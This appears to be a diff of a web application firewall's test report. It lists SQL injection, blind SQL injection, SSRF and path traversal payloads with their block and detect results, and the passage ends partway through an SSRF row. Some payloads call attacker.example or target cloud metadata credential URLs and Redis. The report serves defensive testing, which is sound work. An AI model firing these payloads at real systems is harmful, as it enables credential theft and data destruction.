@@ -1,5 +1,5 @@
 {
- "generated_at": "2026-12-11 14:43:28",
+ "generated_at": "2026-12-11 16:58:53",
  "protections": [
   {
    "key": "sql_injection",
@@ -7,11 +7,14 @@
    "rule": "SQLI-001",
    "attacks_total": 16,
    "blocked_on": 16,
-   "passed_off": 16,
+   "passed_off": 12,
    "monitor_passed_and_logged": 16,
    "benign_total": 8,
    "false_positives_on": 0,
    "missed": [],
+   "caught_by_others_off": [
+    "BSQLI-001"
+   ],
    "false_positive_payloads": [],
    "rows": [
     {
@@ -93,6 +96,7 @@
      "vector": "query",
      "status": 403,
      "rules": [
+      "BSQLI-001",
       "SQLI-001"
      ],
      "decision": "blocked",
@@ -105,6 +109,7 @@
      "vector": "json-body",
      "status": 403,
      "rules": [
+      "BSQLI-001",
       "SQLI-001"
      ],
      "decision": "blocked",
@@ -189,6 +194,7 @@
      "vector": "query",
      "status": 403,
      "rules": [
+      "BSQLI-001",
       "SQLI-001"
      ],
      "decision": "blocked",
@@ -201,6 +207,7 @@
      "vector": "json-body",
      "status": 403,
      "rules": [
+      "BSQLI-001",
       "SQLI-001"
      ],
      "decision": "blocked",
@@ -351,9 +358,11 @@
      "kind": "attack",
      "payload": "1' AND SLEEP(5)--",
      "vector": "query",
-     "status": 200,
-     "rules": [],
-     "decision": "allowed",
+     "status": 403,
+     "rules": [
+      "BSQLI-001"
+     ],
+     "decision": "blocked",
      "logged": true
     },
     {
@@ -361,9 +370,11 @@
      "kind": "attack",
      "payload": "1' AND SLEEP(5)--",
      "vector": "json-body",
-     "status": 200,
-     "rules": [],
-     "decision": "allowed",
+     "status": 403,
+     "rules": [
+      "BSQLI-001"
+     ],
+     "decision": "blocked",
      "logged": true
     },
     {
@@ -431,9 +442,11 @@
      "kind": "attack",
      "payload": "1' AND extractvalue(1,concat(0x7e,version()))--",
      "vector": "query",
-     "status": 200,
-     "rules": [],
-     "decision": "allowed",
+     "status": 403,
+     "rules": [
+      "BSQLI-001"
+     ],
+     "decision": "blocked",
      "logged": true
     },
     {
@@ -441,9 +454,11 @@
      "kind": "attack",
      "payload": "1' AND extractvalue(1,concat(0x7e,version()))--",
      "vector": "json-body",
-     "status": 200,
-     "rules": [],
-     "decision": "allowed",
+     "status": 403,
+     "rules": [
+      "BSQLI-001"
+     ],
+     "decision": "blocked",
      "logged": true
     },
     {
@@ -605,6 +620,7 @@
      "vector": "query",
      "status": 200,
      "rules": [
+      "BSQLI-001",
       "SQLI-001"
      ],
      "decision": "detected",
@@ -617,6 +633,7 @@
      "vector": "json-body",
      "status": 200,
      "rules": [
+      "BSQLI-001",
       "SQLI-001"
      ],
      "decision": "detected",
@@ -701,6 +718,7 @@
      "vector": "query",
      "status": 200,
      "rules": [
+      "BSQLI-001",
       "SQLI-001"
      ],
      "decision": "detected",
@@ -713,6 +731,7 @@
      "vector": "json-body",
      "status": 200,
      "rules": [
+      "BSQLI-001",
       "SQLI-001"
      ],
      "decision": "detected",
@@ -811,6 +830,7 @@
    "benign_total": 8,
    "false_positives_on": 0,
    "missed": [],
+   "caught_by_others_off": [],
    "false_positive_payloads": [],
    "rows": [
     {
@@ -1605,11 +1625,14 @@
    "rule": "TRAV-001",
    "attacks_total": 16,
    "blocked_on": 16,
-   "passed_off": 16,
+   "passed_off": 14,
    "monitor_passed_and_logged": 16,
    "benign_total": 8,
    "false_positives_on": 0,
    "missed": [],
+   "caught_by_others_off": [
+    "CLOUD-001"
+   ],
    "false_positive_payloads": [],
    "rows": [
     {
@@ -1763,6 +1786,7 @@
      "vector": "query",
      "status": 403,
      "rules": [
+      "CLOUD-001",
       "TRAV-001"
      ],
      "decision": "blocked",
@@ -1775,6 +1799,7 @@
      "vector": "json-body",
      "status": 403,
      "rules": [
+      "CLOUD-001",
       "TRAV-001"
      ],
      "decision": "blocked",
@@ -2009,9 +2034,11 @@
      "kind": "attack",
      "payload": "/proc/self/environ",
      "vector": "query",
-     "status": 200,
-     "rules": [],
-     "decision": "allowed",
+     "status": 403,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "blocked",
      "logged": true
     },
     {
@@ -2019,9 +2046,11 @@
      "kind": "attack",
      "payload": "/proc/self/environ",
      "vector": "json-body",
-     "status": 200,
-     "rules": [],
-     "decision": "allowed",
+     "status": 403,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "blocked",
      "logged": true
     },
     {
@@ -2275,6 +2304,7 @@
      "vector": "query",
      "status": 200,
      "rules": [
+      "CLOUD-001",
       "TRAV-001"
      ],
      "decision": "detected",
@@ -2287,6 +2317,7 @@
      "vector": "json-body",
      "status": 200,
      "rules": [
+      "CLOUD-001",
       "TRAV-001"
      ],
      "decision": "detected",
@@ -2409,6 +2440,7 @@
    "benign_total": 8,
    "false_positives_on": 0,
    "missed": [],
+   "caught_by_others_off": [],
    "false_positive_payloads": [],
    "rows": [
     {
@@ -3198,6 +3230,5307 @@
    ]
   },
   {
+   "key": "blind_sql_injection",
+   "title": "Blind SQL Injection Protection",
+   "rule": "BSQLI-001",
+   "attacks_total": 16,
+   "blocked_on": 16,
+   "passed_off": 4,
+   "monitor_passed_and_logged": 16,
+   "benign_total": 8,
+   "false_positives_on": 0,
+   "missed": [],
+   "caught_by_others_off": [
+    "SQLI-001"
+   ],
+   "false_positive_payloads": [],
+   "rows": [
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "1 AND ASCII(SUBSTRING(version(),1,1))>52",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "BSQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "1 AND ASCII(SUBSTRING(version(),1,1))>52",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "BSQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "1; WAITFOR DELAY '0:0:5'--",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "BSQLI-001",
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "1; WAITFOR DELAY '0:0:5'--",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "BSQLI-001",
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "1 AND 1=2--",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "BSQLI-001",
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "1 AND 1=2--",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "BSQLI-001",
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "1' AND IF(1=1,SLEEP(5),0)--",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "BSQLI-001",
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "1' AND IF(1=1,SLEEP(5),0)--",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "BSQLI-001",
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "1 AND SL/**/EEP(5)",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "BSQLI-001",
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "1 AND SL/**/EEP(5)",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "BSQLI-001",
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "1' AND '1'='2",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "BSQLI-001",
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "1' AND '1'='2",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "BSQLI-001",
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "1; EXEC master..xp_dirtree '\\\\attacker.example\\x'--",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "BSQLI-001",
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "1; EXEC master..xp_dirtree '\\\\attacker.example\\x'--",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "BSQLI-001",
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "1 AND UTL_HTTP.REQUEST('http://attacker.example')=1",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "BSQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "1 AND UTL_HTTP.REQUEST('http://attacker.example')=1",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "BSQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "Sleep well after dinner",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "Sleep well after dinner",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "mid-size pizza",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "mid-size pizza",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "length 30 cm",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "length 30 cm",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "case of water",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "case of water",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "1 AND ASCII(SUBSTRING(version(),1,1))>52",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "1 AND ASCII(SUBSTRING(version(),1,1))>52",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "1; WAITFOR DELAY '0:0:5'--",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "1; WAITFOR DELAY '0:0:5'--",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "1 AND 1=2--",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "1 AND 1=2--",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "1' AND IF(1=1,SLEEP(5),0)--",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "1' AND IF(1=1,SLEEP(5),0)--",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "1 AND SL/**/EEP(5)",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "1 AND SL/**/EEP(5)",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "1' AND '1'='2",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "1' AND '1'='2",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "1; EXEC master..xp_dirtree '\\\\attacker.example\\x'--",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "1; EXEC master..xp_dirtree '\\\\attacker.example\\x'--",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "1 AND UTL_HTTP.REQUEST('http://attacker.example')=1",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "1 AND UTL_HTTP.REQUEST('http://attacker.example')=1",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "Sleep well after dinner",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "Sleep well after dinner",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "mid-size pizza",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "mid-size pizza",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "length 30 cm",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "length 30 cm",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "case of water",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "case of water",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "1 AND ASCII(SUBSTRING(version(),1,1))>52",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "BSQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "1 AND ASCII(SUBSTRING(version(),1,1))>52",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "BSQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "1; WAITFOR DELAY '0:0:5'--",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "BSQLI-001",
+      "SQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "1; WAITFOR DELAY '0:0:5'--",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "BSQLI-001",
+      "SQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "1 AND 1=2--",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "BSQLI-001",
+      "SQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "1 AND 1=2--",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "BSQLI-001",
+      "SQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "1' AND IF(1=1,SLEEP(5),0)--",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "BSQLI-001",
+      "SQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "1' AND IF(1=1,SLEEP(5),0)--",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "BSQLI-001",
+      "SQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "1 AND SL/**/EEP(5)",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "BSQLI-001",
+      "SQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "1 AND SL/**/EEP(5)",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "BSQLI-001",
+      "SQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "1' AND '1'='2",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "BSQLI-001",
+      "SQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "1' AND '1'='2",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "BSQLI-001",
+      "SQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "1; EXEC master..xp_dirtree '\\\\attacker.example\\x'--",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "BSQLI-001",
+      "SQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "1; EXEC master..xp_dirtree '\\\\attacker.example\\x'--",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "BSQLI-001",
+      "SQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "1 AND UTL_HTTP.REQUEST('http://attacker.example')=1",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "BSQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "1 AND UTL_HTTP.REQUEST('http://attacker.example')=1",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "BSQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "Sleep well after dinner",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "Sleep well after dinner",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "mid-size pizza",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "mid-size pizza",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "length 30 cm",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "length 30 cm",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "case of water",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "case of water",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    }
+   ]
+  },
+  {
+   "key": "ssrf",
+   "title": "SSRF & Cloud Metadata Protection",
+   "rule": "SSRF-001",
+   "attacks_total": 16,
+   "blocked_on": 16,
+   "passed_off": 16,
+   "monitor_passed_and_logged": 16,
+   "benign_total": 8,
+   "false_positives_on": 0,
+   "missed": [],
+   "caught_by_others_off": [],
+   "false_positive_payloads": [],
+   "rows": [
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "http://metadata.google.internal/computeMetadata/v1/",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "http://metadata.google.internal/computeMetadata/v1/",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "http://2852039166/",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "http://2852039166/",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "http://0xa9fea9fe/",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "http://0xa9fea9fe/",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "http://[::ffff:169.254.169.254]/",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "http://[::ffff:169.254.169.254]/",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "gopher://127.0.0.1:6379/_FLUSHALL",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "gopher://127.0.0.1:6379/_FLUSHALL",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "http://169.254.169.254.nip.io/",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "http://169.254.169.254.nip.io/",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "http://100.100.100.200/latest/meta-data/",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "http://100.100.100.200/latest/meta-data/",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "https://images.unsplash.com/photo-1.jpg",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "https://images.unsplash.com/photo-1.jpg",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "https://chillibek.online/",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "https://chillibek.online/",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "0.5",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "0.5",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "10.5",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "10.5",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "http://metadata.google.internal/computeMetadata/v1/",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "http://metadata.google.internal/computeMetadata/v1/",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "http://2852039166/",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "http://2852039166/",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "http://0xa9fea9fe/",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "http://0xa9fea9fe/",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "http://[::ffff:169.254.169.254]/",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "http://[::ffff:169.254.169.254]/",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "gopher://127.0.0.1:6379/_FLUSHALL",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
